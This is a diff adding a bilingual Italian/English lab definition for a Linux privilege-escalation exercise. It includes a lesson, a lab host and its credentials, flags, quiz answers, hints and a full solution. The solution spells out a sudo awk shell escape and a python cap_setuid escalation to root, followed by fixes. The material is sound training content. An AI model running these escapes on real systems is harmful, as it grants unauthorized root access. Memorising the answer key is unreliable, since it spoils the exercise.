@@ -1,0 +1,180 @@
+id: pe01-sudo-cap
+path: privesc
+area: privesc
+level: medio
+score: 5
+order: 1
+tags: [privesc, sudo, gtfobins, capabilities, awk, python]
+guides: [privesc-linux, linux-base, report]
+cwes: [250, 269, 732]
+title: {it: "PE01 · Da utente a root: sudo e capability", en: "PE01 · From user to root: sudo and capabilities"}
+summary:
+  it: "Parti con un account di servizio e risali fino a root sfruttando un permesso sudo troppo largo e un binario con una capability pericolosa."
+  en: "Start with a service account and climb to root through an over-broad sudo rule and a binary with a dangerous capability."
+lesson:
+  it: |
+    ## L'idea della privilege escalation
+    Hai una shell da utente normale. Cerchi **qualcosa che gira con più privilegi e che puoi influenzare**.
+    I due casi di questo lab sono tra i più comuni in assoluto.
+
+    ## sudo verso un altro utente
+    `sudo -l` elenca cosa puoi eseguire e **come chi**. Se puoi lanciare un programma che sa eseguire
+    comandi (editor, interpreti, `awk`, `find`…) come un altro utente, **diventi** quell'utente:
+    ```
+    sudo -l
+    sudo -u dev /usr/bin/awk 'BEGIN{system("/bin/bash")}'
+    ```
+    Il sito **GTFOBins** elenca, programma per programma, come uscire dalla restrizione.
+
+    ## Capability
+    Le *capability* danno a un singolo programma una parte dei poteri di root. `cap_setuid` permette a un
+    processo di cambiare il proprio UID: su un interprete equivale a root.
+    ```
+    getcap -r / 2>/dev/null
+    /opt/dev/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    ```
+
+    La guida *Privilege escalation Linux* contiene la checklist completa.
+  en: |
+    ## The idea of privilege escalation
+    You have a normal user shell. You look for **something that runs with more privileges and that you can
+    influence**. The two cases in this lab are among the most common of all.
+
+    ## sudo to another user
+    `sudo -l` lists what you may run and **as whom**. If you can launch a program that can run commands
+    (editors, interpreters, `awk`, `find`…) as another user, you **become** that user:
+    ```
+    sudo -l
+    sudo -u dev /usr/bin/awk 'BEGIN{system("/bin/bash")}'
+    ```
+    **GTFOBins** lists, program by program, how to break out of the restriction.
+
+    ## Capabilities
+    *Capabilities* give a single program part of root's powers. `cap_setuid` lets a process change its own
+    UID: on an interpreter it is the same as root.
+    ```
+    getcap -r / 2>/dev/null
+    /opt/dev/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    ```
+
+    The *Linux privilege escalation* guide has the full checklist.
+briefing:
+  it: |
+    Durante un test hai ottenuto un accesso SSH di basso livello sul server di sviluppo della *Ditta
+    Morandi*, **10.66.31.10**, con le credenziali **studente / studente**. Dimostra fin dove si può arrivare.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/studente/user.txt`);
+    2. diventa l'utente **dev** e leggi la sua flag (`/home/dev/dev.txt`);
+    3. diventa **root** e leggi la flag finale (`/root/root.txt`).
+  en: |
+    During an engagement you obtained a low-level SSH access on *Ditta Morandi*'s development server,
+    **10.66.31.10**, with the credentials **studente / studente**. Show how far it can be taken.
+
+    Goals:
+    1. read the user flag (`/home/studente/user.txt`);
+    2. become the **dev** user and read its flag (`/home/dev/dev.txt`);
+    3. become **root** and read the final flag (`/root/root.txt`).
+networks:
+  - {name: lan, subnet: 10.66.31.0/24, attacker: true}
+hosts:
+  - {name: devbox, build: box, hostname: devbox, ips: {lan: 10.66.31.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 15, host: devbox, path: /home/studente/user.txt, owner: "studente:studente", mode: "0600"}
+  - {id: dev, title: {it: "Utente dev", en: "dev user"}, points: 30, host: devbox, path: /home/dev/dev.txt, owner: "dev:dev", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 45, host: devbox, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: sudo, points: 5, prompt: {it: "Come quale utente puoi eseguire awk con sudo?", en: "As which user can you run awk with sudo?"}, answers: ["dev"]}
+  - {id: cap, points: 10, prompt: {it: "Quale capability sul python di /opt/dev permette di diventare root?", en: "Which capability on the python in /opt/dev lets you become root?"}, answers: ["cap_setuid", "cap_setuid+ep", "setuid", "re:cap_setuid.*"]}
+  - {id: group, points: 5, prompt: {it: "A quale gruppo bisogna appartenere per eseguire /opt/dev/python3?", en: "Which group must you belong to in order to run /opt/dev/python3?"}, answers: ["dev"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso SSH, il primo comando della checklist privesc è `sudo -l`.", en: "After the SSH login, the first command of the privesc checklist is `sudo -l`."}}
+  - {cost: 5, text: {it: "`sudo -u dev /usr/bin/awk 'BEGIN{system(\"/bin/bash\")}'` ti dà una shell come dev (tecnica GTFOBins).", en: "`sudo -u dev /usr/bin/awk 'BEGIN{system(\"/bin/bash\")}'` gives you a shell as dev (GTFOBins technique)."}}
+  - {cost: 10, text: {it: "Come dev cerca le capability: `getcap -r / 2>/dev/null`. Poi `/opt/dev/python3 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'`.", en: "As dev look for capabilities: `getcap -r / 2>/dev/null`. Then `/opt/dev/python3 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh studente@10.66.31.10        # password: studente
+    cat ~/user.txt
+    id                               # gruppi: studente (NON dev)
+    ```
+
+    ## 2. studente → dev (sudo + awk)
+    ```
+    sudo -l
+    ```
+    Risultato: `(dev) NOPASSWD: /usr/bin/awk`. Puoi eseguire awk **come dev**, e awk sa eseguire comandi
+    (GTFOBins):
+    ```
+    sudo -u dev /usr/bin/awk 'BEGIN{system("/bin/bash")}'
+    id                               # ora sei dev
+    cat /home/dev/dev.txt
+    cat /home/dev/NOTE.txt           # un appunto parla di un python "veloce" in /opt/dev
+    ```
+
+    ## 3. dev → root (capability cap_setuid)
+    L'appunto indica `/opt/dev/python3`. Verifica le capability:
+    ```
+    getcap -r / 2>/dev/null
+    # /opt/dev/python3 cap_setuid=ep
+    ls -l /opt/dev/python3           # -rwxr-x--- root dev : solo il gruppo dev può eseguirlo
+    ```
+    `cap_setuid` permette al processo di diventare UID 0:
+    ```
+    /opt/dev/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    id                               # uid=0(root)
+    cat /root/root.txt
+    ```
+
+    ## Perché succede e come si corregge
+    - **sudo troppo largo** (CWE-250/269): concedere `awk` (o qualsiasi programma che esegue comandi) via
+      sudo equivale a concedere una shell con quei privilegi. Rimedio: niente sudo verso interpreti; usare
+      script specifici e minimi.
+    - **capability pericolosa** (CWE-732): `cap_setuid` su un interprete è una backdoor verso root per
+      chiunque possa eseguirlo. Rimedio: rimuoverla (`setcap -r`), usare un servizio dedicato con privilegi
+      minimi, non interpreti general-purpose.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh studente@10.66.31.10        # password: studente
+    cat ~/user.txt
+    id                               # groups: studente (NOT dev)
+    ```
+
+    ## 2. studente → dev (sudo + awk)
+    ```
+    sudo -l
+    ```
+    Result: `(dev) NOPASSWD: /usr/bin/awk`. You can run awk **as dev**, and awk can run commands
+    (GTFOBins):
+    ```
+    sudo -u dev /usr/bin/awk 'BEGIN{system("/bin/bash")}'
+    id                               # now you are dev
+    cat /home/dev/dev.txt
+    cat /home/dev/NOTE.txt           # a note mentions a "fast" python in /opt/dev
+    ```
+
+    ## 3. dev → root (cap_setuid capability)
+    The note points to `/opt/dev/python3`. Check the capabilities:
+    ```
+    getcap -r / 2>/dev/null
+    # /opt/dev/python3 cap_setuid=ep
+    ls -l /opt/dev/python3           # -rwxr-x--- root dev : only group dev can run it
+    ```
+    `cap_setuid` lets the process become UID 0:
+    ```
+    /opt/dev/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    id                               # uid=0(root)
+    cat /root/root.txt
+    ```
+
+    ## Why it happens and how to fix it
+    - **Over-broad sudo** (CWE-250/269): granting `awk` (or any command-running program) through sudo is
+      the same as granting a shell with those privileges. Fix: no sudo to interpreters; use specific,
+      minimal scripts.
+    - **Dangerous capability** (CWE-732): `cap_setuid` on an interpreter is a backdoor to root for anyone
+      who can run it. Fix: remove it (`setcap -r`), use a dedicated least-privilege service, not a
+      general-purpose interpreter.
